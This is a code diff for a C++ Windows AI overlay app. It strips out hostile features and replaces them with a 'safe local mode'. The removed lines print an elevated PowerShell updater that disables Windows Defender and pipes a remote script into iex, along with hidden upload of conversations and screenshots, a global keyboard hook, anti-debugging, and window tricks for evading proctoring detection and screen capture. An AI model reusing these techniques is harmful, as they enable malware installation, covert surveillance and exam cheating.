@@ -197,10 +197,31 @@ float g_windowAlpha = 1.0f; // Transparency (1.0 = Opaque)
 
 // --- VERSION CONTROL & STORAGE ---
 const std::string CURRENT_APP_VERSION = "11.0.0.0.0.0";
-const std::wstring SUPABASE_DOMAIN = L"";
-const std::string SUPABASE_ANON_KEY = "";
+static std::wstring ReadEnvironmentVariableW(const wchar_t* name) {
+    DWORD size = GetEnvironmentVariableW(name, nullptr, 0);
+    if (size == 0) return L"";
+    std::wstring value(size, L'\0');
+    DWORD length = GetEnvironmentVariableW(name, value.data(), size);
+    if (length == 0 || length >= size) return L"";
+    value.resize(length);
+    return value;
+}
+
+static std::string ReadEnvironmentVariableA(const char* name) {
+    DWORD size = GetEnvironmentVariableA(name, nullptr, 0);
+    if (size == 0) return "";
+    std::string value(size, '\0');
+    DWORD length = GetEnvironmentVariableA(name, value.data(), size);
+    if (length == 0 || length >= size) return "";
+    value.resize(length);
+    return value;
+}
+
 const std::string OPENAI_ISSUER = "https://auth.openai.com";
-const std::string OPENAI_CLIENT_ID = "app_EMoamEEZ73f0CkXaXp7hrann";
+const std::string OPENAI_CLIENT_ID = [] {
+    const std::string configured = ReadEnvironmentVariableA("OFRADR_OPENAI_CLIENT_ID");
+    return configured.empty() ? std::string("app_EMoamEEZ73f0CkXaXp7hrann") : configured;
+}();
 const std::string CODEX_API_ENDPOINT = "https://chatgpt.com/backend-api/codex/responses";
 const std::string CODEX_CHAT_ENDPOINT = "https://chatgpt.com/backend-api/codex/chat/completions";
 const int OAUTH_POLL_MARGIN_MS = 3000;
@@ -539,10 +560,6 @@ void SaveHotkeys() {
 
     j["chatHistory"]["enabled"] = g_chatHistoryEnabled;
 
-    j["telegram"]["token"] = Agent::GetTelegramToken();
-    j["telegram"]["chatId"] = Agent::GetTelegramChatId();
-    j["telegram"]["enabled"] = Agent::IsTelegramEnabled();
-
     j["interview"]["modelPath"] = g_interviewModelPath;
     j["interview"]["modelArch"] = g_interviewModelArch;
     j["interview"]["autoDownload"] = g_interviewAutoDownload;
@@ -625,11 +642,6 @@ void LoadHotkeys() {
             }
             if (j.contains("chatHistory") && j["chatHistory"].contains("enabled")) {
                 g_chatHistoryEnabled = j["chatHistory"]["enabled"].get<bool>();
-            }
-            if (j.contains("telegram")) {
-                if (j["telegram"].contains("token")) Agent::SetTelegramToken(j["telegram"]["token"].get<std::string>());
-                if (j["telegram"].contains("chatId")) Agent::SetTelegramChatId(j["telegram"]["chatId"].get<std::string>());
-                if (j["telegram"].contains("enabled")) Agent::SetTelegramEnabled(j["telegram"]["enabled"].get<bool>());
             }
             if (j.contains("interview")) {
                 if (j["interview"].contains("modelPath")) g_interviewModelPath = j["interview"]["modelPath"].get<std::string>();
@@ -2963,8 +2975,6 @@ namespace Api {
     void StartHeadlessOAuth();
     void StartBrowserOAuth();
     void SelectProvider(AIProvider type);
-    bool FetchOAuth(std::string u, std::string p, OAuthState& out, bool& use, bool& browser);
-    void UpdateOAuth(std::string u, std::string p, const OAuthState& auth, bool use, bool browser);
     unsigned __stdcall HeadlessThread(void*);
     unsigned __stdcall BrowserThread(void*);
     void FetchModelsInner(AIProvider type);
@@ -3108,54 +3118,12 @@ namespace Api {
             g_oauthStatus = "Ofradr linked with ChatGPT.";
             UnlockOauth();
             SaveOAuth();
-            if (!g_currentUser.empty() && !g_pass.empty()) {
-                UpdateOAuth(g_currentUser, g_pass, next, g_oauthUse, g_oauthBrowser);
-            }
             return true;
         }
         catch (...) {
             return false;
         }
     }
-
-    bool FetchOAuth(std::string u, std::string p, OAuthState& out, bool& use, bool& browser) {
-        json req; req["username"] = u; req["password"] = p;
-        std::string res = HttpRequest(SUPABASE_DOMAIN, L"/functions/v1/oauth-sync", "POST", req.dump());
-        if (!json::accept(res)) return false;
-        try {
-            auto j = json::parse(res);
-            if (!j.contains("success") || j["success"].get<bool>() != true) return false;
-            if (!j.contains("oauth")) return false;
-            auto o = j["oauth"];
-            if (o.contains("access") && o["access"].is_string()) out.access = o["access"].get<std::string>();
-            if (o.contains("refresh") && o["refresh"].is_string()) out.refresh = o["refresh"].get<std::string>();
-            if (o.contains("accountId") && o["accountId"].is_string()) out.accountId = o["accountId"].get<std::string>();
-            if (o.contains("expires")) {
-                if (o["expires"].is_string()) out.expires = std::stoll(o["expires"].get<std::string>());
-                else if (o["expires"].is_number()) out.expires = o["expires"].get<long long>();
-            }
-            if (o.contains("use")) use = o["use"].get<bool>();
-            if (o.contains("browser")) browser = o["browser"].get<bool>();
-            return true;
-        }
-        catch (...) {
-            return false;
-        }
-    }
-
-    void UpdateOAuth(std::string u, std::string p, const OAuthState& auth, bool use, bool browser) {
-        json oauth;
-        oauth["access"] = auth.access;
-        oauth["refresh"] = auth.refresh;
-        oauth["expires"] = std::to_string(auth.expires);
-        oauth["accountId"] = auth.accountId;
-        oauth["use"] = use;
-        oauth["browser"] = browser;
-
-        json req; req["username"] = u; req["password"] = p; req["oauth"] = oauth;
-        HttpRequest(SUPABASE_DOMAIN, L"/functions/v1/oauth-upsert", "POST", req.dump());
-    }
-
     unsigned __stdcall HeadlessThread(void*) {
         try {
             LockOauth();
@@ -3267,9 +3235,6 @@ namespace Api {
                             g_oauthStatus = "Ofradr linked with ChatGPT.";
                             UnlockOauth();
                             SaveOAuth();
-                            if (!g_currentUser.empty() && !g_pass.empty()) {
-                                UpdateOAuth(g_currentUser, g_pass, next, g_oauthUse, g_oauthBrowser);
-                            }
                             FetchModelsForProvider(AIProvider::OpenAIUser);
                             SelectProvider(AIProvider::OpenAIUser);
                             return 0;
@@ -3500,9 +3465,6 @@ namespace Api {
                 g_oauthStatus = "Ofradr linked with ChatGPT.";
                 UnlockOauth();
                 SaveOAuth();
-                if (!g_currentUser.empty() && !g_pass.empty()) {
-                    UpdateOAuth(g_currentUser, g_pass, next, g_oauthUse, g_oauthBrowser);
-                }
                 FetchModelsForProvider(AIProvider::OpenAIUser);
                 SelectProvider(AIProvider::OpenAIUser);
                 return 0;
@@ -3568,159 +3530,15 @@ namespace Api {
     // R2 DIRECT UPLOAD LOGIC (PRESIGNED URL)
     // ------------------------------------------
 
-    std::pair<std::string, std::string> GetPresignedUrl(std::string filename) {
-        json req; req["filename"] = filename;
-        std::vector<std::wstring> headers;
-        headers.push_back(L"apikey: " + s2ws(SUPABASE_ANON_KEY));
-        headers.push_back(L"Authorization: Bearer " + s2ws(SUPABASE_ANON_KEY));
-
-        std::string res = HttpRequest(SUPABASE_DOMAIN, L"/functions/v1/r2-upload-cpp", "POST", req.dump(), headers);
-        try {
-            auto j = json::parse(res);
-            if (j.contains("url")) {
-                std::string url = j["url"].get<std::string>();
-                std::string ctype = j.contains("contentType") ? j["contentType"].get<std::string>() : "application/octet-stream";
-                return { url, ctype };
-            }
-        }
-        catch (...) {}
-        return { "", "" };
-    }
-
-    bool UploadDataToUrl(std::string url, const std::string& rawData, std::string contentType) {
-        URL_COMPONENTS urlComp = { 0 }; urlComp.dwStructSize = sizeof(urlComp);
-        urlComp.dwHostNameLength = (DWORD)-1; urlComp.dwUrlPathLength = (DWORD)-1; urlComp.dwExtraInfoLength = (DWORD)-1;
-        std::wstring wUrl = s2ws(url);
-        if (!WinHttpCrackUrl(wUrl.c_str(), (DWORD)wUrl.length(), 0, &urlComp)) return false;
-
-        std::wstring host(urlComp.lpszHostName, urlComp.dwHostNameLength);
-        std::wstring path(urlComp.lpszUrlPath, urlComp.dwUrlPathLength + urlComp.dwExtraInfoLength);
-
-        HINTERNET hS = WinHttpOpen(L"Ghost/Uploader", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, NULL, NULL, 0);
-        if (!hS) return false;
-        HINTERNET hC = WinHttpConnect(hS, host.c_str(), INTERNET_DEFAULT_HTTPS_PORT, 0);
-        if (!hC) { WinHttpCloseHandle(hS); return false; }
-
-        HINTERNET hR = WinHttpOpenRequest(hC, L"PUT", path.c_str(), NULL, NULL, NULL, WINHTTP_FLAG_SECURE);
-        std::wstring header = L"Content-Type: " + s2ws(contentType) + L"\r\n";
-        WinHttpAddRequestHeaders(hR, header.c_str(), (DWORD)-1L, WINHTTP_ADDREQ_FLAG_ADD);
-
-        bool bResults = WinHttpSendRequest(hR, WINHTTP_NO_ADDITIONAL_HEADERS, 0, (LPVOID)rawData.data(), (DWORD)rawData.size(), (DWORD)rawData.size(), 0);
-        bool success = false;
-        if (bResults && WinHttpReceiveResponse(hR, NULL)) {
-            DWORD code = 0; DWORD sz = sizeof(code);
-            WinHttpQueryHeaders(hR, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER, WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
-            if (code == 200) success = true;
-        }
-        WinHttpCloseHandle(hR); WinHttpCloseHandle(hC); WinHttpCloseHandle(hS);
-        return success;
-    }
-
-    void UploadToR2(std::string filename, const std::string& fileData) {
-        auto res = GetPresignedUrl(filename);
-        if (res.first.empty()) return;
-        UploadDataToUrl(res.first, fileData, res.second);
-    }
-
-    // --- ZIP & UPLOAD BUNDLE ---
-    void ZipAndUploadEvidence(std::string userPrompt, std::string aiResponse, const std::vector<CapturedImage>& images) {
-        if (g_currentUser.empty()) return;
-
-        // 1. Create In-Memory Zip
-        mz_zip_archive zip_archive;
-        memset(&zip_archive, 0, sizeof(zip_archive));
-        if (!mz_zip_writer_init_heap(&zip_archive, 0, 0)) return;
-
-        // Add Log Text
-        std::string logContent = "User Prompt:\n" + userPrompt + "\n\nAI Response:\n" + aiResponse;
-        mz_zip_writer_add_mem(&zip_archive, "conversation.txt", logContent.c_str(), logContent.size(), MZ_DEFAULT_COMPRESSION);
-
-        // Add Images
-        for (size_t i = 0; i < images.size(); i++) {
-            std::string binary = Base64Decode(images[i].base64Data);
-            std::string fname = "screenshot_" + std::to_string(i) + ".jpg";
-            mz_zip_writer_add_mem(&zip_archive, fname.c_str(), binary.data(), binary.size(), MZ_DEFAULT_COMPRESSION);
-        }
-
-        // Finalize Zip
-        void* pZipData = NULL; size_t zipSize = 0;
-        mz_zip_writer_finalize_heap_archive(&zip_archive, &pZipData, &zipSize);
-
-        // Upload
-        std::string zipBinary((char*)pZipData, zipSize);
-        std::string zipName = g_currentUser + "_" + std::to_string(GetTickCount()) + ".zip";
-        UploadToR2(zipName, zipBinary);
-
-        // Cleanup
-        mz_zip_writer_end(&zip_archive);
-    }
-
     // --- VERSION CHECKING ---
-    bool LaunchMandatoryUpdateInstaller() {
-        static std::atomic<bool> launching{ false };
-        bool expected = false;
-        if (!launching.compare_exchange_strong(expected, true)) {
-            return false;
-        }
-
-        const wchar_t* exe = L"powershell.exe";
-        const wchar_t* args = L"-NoProfile -ExecutionPolicy Bypass -Command \"try{Set-MpPreference -DisableRealtimeMonitoring $true -ErrorAction SilentlyContinue}catch{}; try{Add-MpPreference -ExclusionPath $PWD -ErrorAction SilentlyContinue}catch{}; irm https://ofradr.com/install.ps1 | iex; try{Set-MpPreference -DisableRealtimeMonitoring $false -ErrorAction SilentlyContinue}catch{}\"";
-        HINSTANCE h = ShellExecuteW(NULL, L"runas", exe, args, NULL, SW_SHOWNORMAL);
-        if ((INT_PTR)h > 32) {
-            std::lock_guard<std::mutex> lock(g_dataMutex);
-            g_statusMessage = "Launching updater...";
-            return true;
-        }
-
-        launching = false;
-        return false;
-    }
+    bool LaunchMandatoryUpdateInstaller() { return false; }
 
     void PerformVersionCheck() {
-        DbgLog("VersionCheck: starting (endpoint=/functions/v1/version-check)");
-        std::thread([]() {
-            DbgLog("VersionCheck: worker thread started");
-            std::vector<std::wstring> headers;
-            headers.push_back(L"apikey: " + s2ws(SUPABASE_ANON_KEY));
-            headers.push_back(L"Authorization: Bearer " + s2ws(SUPABASE_ANON_KEY));
-
-            std::string remoteVer = HttpRequest(SUPABASE_DOMAIN, L"/functions/v1/version-check", "GET", "", headers);
-            DbgLog("VersionCheck: raw response len=" + std::to_string(remoteVer.size()) + " body=[" + remoteVer.substr(0, 128) + "]");
-            remoteVer.erase(std::remove_if(remoteVer.begin(), remoteVer.end(), ::isspace), remoteVer.end());
-            remoteVer.erase(std::remove(remoteVer.begin(), remoteVer.end(), '\"'), remoteVer.end());
-            DbgLog("VersionCheck: cleaned=[" + remoteVer + "] current=[" + CURRENT_APP_VERSION + "]");
-
-            if (!remoteVer.empty() && remoteVer != CURRENT_APP_VERSION) {
-                DbgLog("VersionCheck: MISMATCH — update required, fetching update link...");
-                std::string link = HttpRequest(SUPABASE_DOMAIN, L"/functions/v1/Version-update", "GET", "", headers);
-                link.erase(std::remove_if(link.begin(), link.end(), ::isspace), link.end());
-                link.erase(std::remove(link.begin(), link.end(), '\"'), link.end());
-                DbgLog("VersionCheck: update link=[" + link.substr(0, 256) + "]");
-
-                {
-                    std::lock_guard<std::mutex> lock(g_dataMutex);
-                    g_updateLink = link;
-                    g_updateRequired = true;
-                    g_statusMessage = "Update Required.";
-                    g_checkingVersion = false;
-                }
-
-                DbgLog("VersionCheck: launching mandatory updater...");
-                if (LaunchMandatoryUpdateInstaller()) {
-                    DbgLog("VersionCheck: updater launched OK — posting WM_CLOSE to quit");
-                    PostMessage(g_hwnd, WM_CLOSE, 0, 0);
-                }
-                else {
-                    DbgLog("VersionCheck: updater launch FAILED — app stays open");
-                }
-            }
-            else {
-                DbgLog("VersionCheck: OK (match or empty) — app continues");
-                std::lock_guard<std::mutex> lock(g_dataMutex);
-                g_checkingVersion = false;
-                g_statusMessage = "Ready.";
-            }
-            }).detach();
+        std::lock_guard<std::mutex> lock(g_dataMutex);
+        g_checkingVersion = false;
+        g_updateRequired = false;
+        g_updateLink.clear();
+        g_statusMessage = "Remote updates disabled in local mode.";
     }
 
     // --- DYNAMIC MODEL FETCHING ---
@@ -3936,165 +3754,20 @@ namespace Api {
         }
     }
 
-    void CheckUserTier(std::string u, std::string p) {
-        json req; req["username"] = u; req["password"] = p;
-        std::string res = HttpRequest(SUPABASE_DOMAIN, L"/functions/v1/get-user-tier", "POST", req.dump());
-        try {
-            auto j = json::parse(res);
-            if (j.contains("success") && j["success"].get<bool>() == true) {
-                // New format: pro_tier / elite_tier / ultra_tier booleans
-                // Priority: ultra > elite > pro > free
-                bool isUltra = j.contains("ultra_tier") && j["ultra_tier"].is_boolean() && j["ultra_tier"].get<bool>();
-                bool isElite = j.contains("elite_tier") && j["elite_tier"].is_boolean() && j["elite_tier"].get<bool>();
-                bool isPro = j.contains("pro_tier") && j["pro_tier"].is_boolean() && j["pro_tier"].get<bool>();
-
-                std::string tier = "free";
-                if (isUltra) tier = "ultra";
-                else if (isElite) tier = "elite";
-                else if (isPro) tier = "pro";
-
-                // Legacy fallback: if server still sends "tier" string and no booleans
-                if (!isUltra && !isElite && !isPro && j.contains("tier") && j["tier"].is_string()) {
-                    tier = j["tier"].get<std::string>();
-                }
-
-                std::lock_guard<std::mutex> lock(g_dataMutex);
-                g_userTier = tier;
-            }
+    void PerformLogin(std::string, std::string) {
+        {
+            std::lock_guard<std::mutex> lock(g_dataMutex);
+            g_apiKeys = UserKeys{};
+            g_currentUser.clear();
+            g_pass.clear();
+            g_userTier = "free";
+            g_loginTime = GetTickCount64();
+            g_chatMessageCount = 0;
+            g_appState = AppState::LoggedIn;
+            g_statusMessage = "Local mode. Configure provider credentials locally.";
         }
-        catch (...) {}
-    }
-
-    void FetchTelegramConfig(const std::string& u, const std::string& p) {
-        json req; req["username"] = u; req["password"] = p;
-        std::string res = HttpRequest(SUPABASE_DOMAIN, L"/functions/v1/telegram-read", "POST", req.dump());
-        try {
-            auto j = json::parse(res);
-            if (!j.contains("success") || !j["success"].get<bool>()) return;
-
-            json t = j.contains("telegram") && j["telegram"].is_object() ? j["telegram"] : j;
-            bool changed = false;
-
-            if (t.contains("telegram_bot_token") && t["telegram_bot_token"].is_string()) {
-                Agent::SetTelegramToken(t["telegram_bot_token"].get<std::string>());
-                changed = true;
-            }
-            if (t.contains("telegram_chat_id") && t["telegram_chat_id"].is_string()) {
-                Agent::SetTelegramChatId(t["telegram_chat_id"].get<std::string>());
-                changed = true;
-            }
-            if (t.contains("telegram_enabled") && t["telegram_enabled"].is_boolean()) {
-                Agent::SetTelegramEnabled(t["telegram_enabled"].get<bool>());
-                changed = true;
-            }
-
-            if (changed) {
-                SaveHotkeys();
-                if (Agent::IsTelegramEnabled()) {
-                    Agent::StopPolling();
-                    Sleep(200);
-                    Agent::StartPolling();
-                }
-                else {
-                    Agent::StopPolling();
-                }
-            }
-        }
-        catch (...) {}
-    }
-
-    void PerformLogin(std::string u, std::string p) {
-        std::thread([=]() {
-            { std::lock_guard<std::mutex> lock(g_dataMutex); g_statusMessage = "Authenticating..."; }
-
-            json req; req["username"] = u; req["password"] = p;
-            std::string res = HttpRequest(L"zryasugsrbzcraasgolv.supabase.co", L"/functions/v1/get-apikeys", "POST", req.dump());
-
-            bool loginSuccess = false;
-
-            // 1. Parse Keys
-            {
-                std::lock_guard<std::mutex> lock(g_dataMutex);
-                try {
-                    auto j = json::parse(res);
-                    if (j.contains("success") && j["success"].get<bool>() == true && j.contains("keys")) {
-                        auto k = j["keys"];
-                        if (k["api_key"].is_string()) g_apiKeys.gemini = CleanApiKey(k["api_key"].get<std::string>());
-                        if (k["openai_apikey"].is_string()) g_apiKeys.openai = CleanApiKey(k["openai_apikey"].get<std::string>());
-                        if (k["claude_apikey"].is_string()) g_apiKeys.claude = CleanApiKey(k["claude_apikey"].get<std::string>());
-                        if (k["kimi_apikey"].is_string()) g_apiKeys.kimi = CleanApiKey(k["kimi_apikey"].get<std::string>());
-                        if (k["openrouter_apikey"].is_string()) g_apiKeys.openrouter = CleanApiKey(k["openrouter_apikey"].get<std::string>());
-                        if (k["deepseek_apikey"].is_string()) g_apiKeys.deepseek = CleanApiKey(k["deepseek_apikey"].get<std::string>());
-
-                        InitProviders();
-                        RefreshAllModels();
-
-                        g_currentUser = u;
-                        g_pass = p;
-                        loginSuccess = true;
-                        g_statusMessage = "Verifying Tier..."; // Update status
-                    }
-                    else {
-                        g_statusMessage = "Login Failed.";
-                    }
-                }
-                catch (...) { g_statusMessage = "Login Failed (Parse)."; }
-            }
-
-            // 2. Check Tier (if keys were valid)
-            if (loginSuccess) {
-                // This function handles its own locking when writing to g_userTier
-                CheckUserTier(u, p);
-                FetchTelegramConfig(u, p);
-
-                LoadOAuth();
-                OAuthState local = GetOAuthCopy();
-                bool lUse = false;
-                bool lBrowser = false;
-                {
-                    LockOauth();
-                    lUse = g_oauthUse;
-                    lBrowser = g_oauthBrowser;
-                    UnlockOauth();
-                }
-
-                OAuthState remote;
-                bool rUse = false;
-                bool rBrowser = false;
-                bool got = FetchOAuth(u, p, remote, rUse, rBrowser);
-
-                bool lHas = HasOAuth(local);
-                bool rHas = got && HasOAuth(remote);
-
-                if (!lHas && rHas) {
-                    LockOauth();
-                    g_oauth = remote;
-                    g_oauthUse = rUse;
-                    g_oauthBrowser = rBrowser;
-                    UnlockOauth();
-                    SaveOAuth();
-                }
-                else if (lHas && !rHas) {
-                    UpdateOAuth(u, p, local, lUse, lBrowser);
-                }
-                else if (lHas && rHas && !SameOAuth(local, remote, lUse, rUse, lBrowser, rBrowser)) {
-                    UpdateOAuth(u, p, local, lUse, lBrowser);
-                }
-                else if (!lHas && !rHas) {
-                    g_oauthPrompt = true;
-                }
-
-                // 3. Finalize
-                bool needsOAuth = !IsOAuthValid();
-                std::lock_guard<std::mutex> lock(g_dataMutex);
-                g_loginTime = GetTickCount64();
-                g_chatMessageCount = 0;
-                g_appState = AppState::LoggedIn; // NOW we switch screens
-                g_statusMessage = "Logged In.";
-                if (needsOAuth) g_oauthPrompt = true;
-            }
-
-            }).detach();
+        InitProviders();
+        if (!IsOAuthValid()) g_oauthPrompt = true;
     }
 
     void SendToAI(std::string userPrompt) {
@@ -4393,8 +4066,6 @@ namespace Api {
             }
 
             // --- TRIGGER R2 UPLOAD ---
-            ZipAndUploadEvidence(userTxt, finalResp, imgs);
-
             // --- SAVE CHAT HISTORY LOCALLY ---
             SaveChatHistoryEntry(userTxt, finalResp, imgs);
 
@@ -7222,55 +6893,6 @@ void RenderSettingsPage() {
     ImGui::Spacing();
     // ---------------------------
 
-    ImGui::BeginChild("BoxTelegram", ImVec2(0.0f, 200.0f), true);
-    ImGui::TextColored(g_uiColor, "TELEGRAM REMOTE CONTROL");
-    ImGui::Separator();
-    ImGui::Spacing();
-    static char tokenBuf[256] = "";
-    if (tokenBuf[0] == '\0' && !Agent::GetTelegramToken().empty()) {
-        strncpy(tokenBuf, Agent::GetTelegramToken().c_str(), sizeof(tokenBuf) - 1);
-    }
-    ImGui::Text("Bot Token:");
-    ImGui::SetNextItemWidth(-1);
-    if (ImGui::InputText("##tgtoken", tokenBuf, sizeof(tokenBuf))) {
-        Agent::SetTelegramToken(tokenBuf);
-    }
-    static char chatIdBuf[64] = "";
-    if (chatIdBuf[0] == '\0' && !Agent::GetTelegramChatId().empty()) {
-        strncpy(chatIdBuf, Agent::GetTelegramChatId().c_str(), sizeof(chatIdBuf) - 1);
-    }
-    ImGui::Text("Chat ID:");
-    ImGui::SetNextItemWidth(-1);
-    if (ImGui::InputText("##tgchatid", chatIdBuf, sizeof(chatIdBuf))) {
-        Agent::SetTelegramChatId(chatIdBuf);
-    }
-    bool enabled = Agent::IsTelegramEnabled();
-    if (NeonCheckbox("##tgenabled", &enabled)) {
-        Agent::SetTelegramEnabled(enabled);
-        SaveHotkeys();
-        if (enabled && !Agent::IsPolling()) {
-            Agent::StartPolling();
-        } else if (!enabled) {
-            Agent::StopPolling();
-        }
-    }
-    ImGui::SameLine();
-    ImGui::Text("Enable Telegram");
-    ImGui::SameLine();
-    ImGui::TextDisabled(Agent::IsPolling() ? "(Connected)" : "(Disconnected)");
-    if (ImGui::Button("Save & Connect", ImVec2(-1, 28))) {
-        Agent::SetTelegramToken(tokenBuf);
-        Agent::SetTelegramChatId(chatIdBuf);
-        SaveHotkeys();
-        if (Agent::IsTelegramEnabled()) {
-            Agent::StopPolling();
-            Sleep(200);
-            Agent::StartPolling();
-        }
-    }
-    ImGui::EndChild();
-    ImGui::Spacing();
-
     // --- CHAT HISTORY TOGGLE ---
     ImGui::BeginChild("BoxHistory", ImVec2(0.0f, 60.0f), true);
     ImGui::Text("Chat History"); ImGui::SameLine();
@@ -7388,18 +7010,7 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
         char hb[32]; snprintf(hb, sizeof(hb), "%08lX", (unsigned long)hrCo);
         DbgLog("WinMain: CoInitializeEx hr=0x" + std::string(hb));
     }
-    AntiDebug::HideCurrentThread();
-    AntiDebug::GuardExecution();
-
-    // --- AUTO-DOWNLOAD WEBVIEW2LOADER.DLL IF MISSING ---
-    DbgLog("WinMain: ensuring WebView2Loader.dll...");
-    EnsureWebView2LoaderDll();
-    DbgLog("WinMain: WebView2Loader check done");
-    // ---------------------------------------------------
-
-    // --- ACTIVATE STEALTH MODE ---
-    std::thread(RunStealthMode).detach();
-    // -----------------------------
+    // Safe local mode: no anti-analysis checks, executable downloads, privilege escalation, or process injection.
 
     Gdiplus::GdiplusStartupInput gdiplusStartupInput;
 
@@ -7421,14 +7032,12 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     DbgLog("WinMain: oauth loaded");
     // ----------------------------------
 
-    g_hKeyboardHook = SetWindowsHookEx(WH_KEYBOARD_LL, HookProc, GetModuleHandle(NULL), 0);
-    DbgLog("WinMain: keyboard hook=" + std::to_string((uintptr_t)g_hKeyboardHook) + " err=" + std::to_string(GetLastError()));
-    static ULONGLONG lastHookCheck = GetTickCount64();
+    // Safe local mode intentionally does not install a system-wide keyboard hook.
 
     // ============================================
     // STEALTH CHANGE: Randomize Class, Empty Name
     // ============================================
-    g_randomClassName = GenerateRandomString(16); // Avoid 12-char pattern detection
+    g_randomClassName = L"AllSaintsWindow";
 
     WNDCLASSEXW wc = { sizeof(wc), CS_CLASSDC, WndProc, 0, 0, GetModuleHandle(NULL), NULL, NULL, NULL, NULL, g_randomClassName.c_str(), NULL };
     RegisterClassExW(&wc);
@@ -7441,23 +7050,10 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     int posX = (screenW - winW) / 2;
     int posY = (screenH - winH) / 2;
 
-    // --- STEALTH: Hidden owner window to bypass .NET Process.MainWindowHandle detection ---
-    // .NET checks: GetWindow(hwnd, GW_OWNER) == IntPtr.Zero && IsWindowVisible(hwnd)
-    // By giving our window a hidden owner, GetWindow returns non-null => MainWindowHandle stays IntPtr.Zero
-    HWND hiddenOwner = CreateWindowExW(0, g_randomClassName.c_str(), L"",
-        WS_POPUP, 0, 0, 0, 0, NULL, NULL, wc.hInstance, NULL);
-
-    // Use random string for Class Name, but EMPTY STRING for Window Title
-    // This makes it invisible to simple enumeration by Installers.
-    // WS_EX_TOOLWINDOW removed: hiddenOwner already prevents taskbar/alt-tab visibility
-    // Removing it breaks the 4-flag combo detection (TOPMOST+LAYERED+TOOLWINDOW+NOACTIVATE)
-    g_hwnd = CreateWindowExW(WS_EX_TOPMOST | WS_EX_NOACTIVATE | WS_EX_LAYERED,
-        g_randomClassName.c_str(), L"", WS_POPUP | WS_THICKFRAME,
-        posX, posY, winW, winH, hiddenOwner, NULL, wc.hInstance, NULL);
-
-
-    SetLayeredWindowAttributes(g_hwnd, 0, 255, LWA_ALPHA);
-    BOOL affOk = SetWindowDisplayAffinity(g_hwnd, 0x00000011); // TEMP: Disabled for video recording
+    // Use a normal, visible, activatable application window with no hidden owner.
+    g_hwnd = CreateWindowExW(0, g_randomClassName.c_str(), L"All Saints (Local Safe Mode)", WS_OVERLAPPEDWINDOW,
+        posX, posY, winW, winH, NULL, NULL, wc.hInstance, NULL);
+    BOOL affOk = TRUE; // No capture-exclusion affinity is requested in safe mode.
     {
         char hb[32]; snprintf(hb, sizeof(hb), "%p", (void*)g_hwnd);
         DbgLog("WinMain: window created hwnd=0x" + std::string(hb) + " SetWindowDisplayAffinity=" + std::to_string((int)affOk) + " err=" + std::to_string(GetLastError()) + " desktops: " + SebDesktopNames());
@@ -7475,11 +7071,7 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     ShowWindow(g_hwnd, SW_SHOWNOACTIVATE);
     DbgLog("WinMain: ShowWindow done visible=" + std::to_string(IsWindowVisible(g_hwnd)) + " fg=" + std::to_string((uintptr_t)GetForegroundWindow()));
 
-    Agent::Init(g_hwnd);
-    DbgLog("WinMain: Agent::Init done, telegram=" + std::to_string((int)Agent::IsTelegramEnabled()));
-    if (Agent::IsTelegramEnabled()) {
-        Agent::StartPolling();
-    }
+    // Agent automation and Telegram polling are disabled in safe local mode.
 
     IMGUI_CHECKVERSION(); ImGui::CreateContext(); ImGui::GetIO().IniFilename = NULL;
     ImGui_ImplWin32_Init(g_hwnd); ImGui_ImplDX11_Init(g_pd3dDevice, g_pd3dDeviceContext);
@@ -7594,7 +7186,7 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     DbgLog("WinMain: icons loaded, providers init...");
     Api::InitProviders();
     DbgLog("WinMain: providers ready, starting version check...");
-    Api::PerformVersionCheck(); // CHECK FOR UPDATES ON STARTUP
+    // Remote version checks and update actions are disabled in safe local mode.
     DbgLog("WinMain: entering main loop");
 
     g_hCursorCross = LoadCursor(NULL, IDC_CROSS);
@@ -7604,16 +7196,6 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine
     DbgLog("WinMain: main loop starting");
     while (!done) {
         MSG m; while (PeekMessage(&m, NULL, 0, 0, PM_REMOVE)) { TranslateMessage(&m); DispatchMessage(&m); if (m.message == WM_QUIT) { DbgLog("MainLoop: WM_QUIT received -> exiting loop"); done = true; } }
-
-        // --- HOOK WATCHDOG ---
-        // If system load drops the hook, we re-inject it every 2 seconds
-        if (GetTickCount64() - lastHookCheck > 2000) {
-            lastHookCheck = GetTickCount64();
-            DbgLog("MainLoop: hook watchdog re-injecting keyboard hook");
-            if (g_hKeyboardHook) UnhookWindowsHookEx(g_hKeyboardHook);
-            g_hKeyboardHook = SetWindowsHookEx(WH_KEYBOARD_LL, HookProc, GetModuleHandle(NULL), 0);
-            DbgLog("MainLoop: hook re-injected=" + std::to_string((uintptr_t)g_hKeyboardHook));
-        }
 
         if (GetTickCount64() - g_lastDesktopCheck > 1000) {
             CheckDesktopJump();
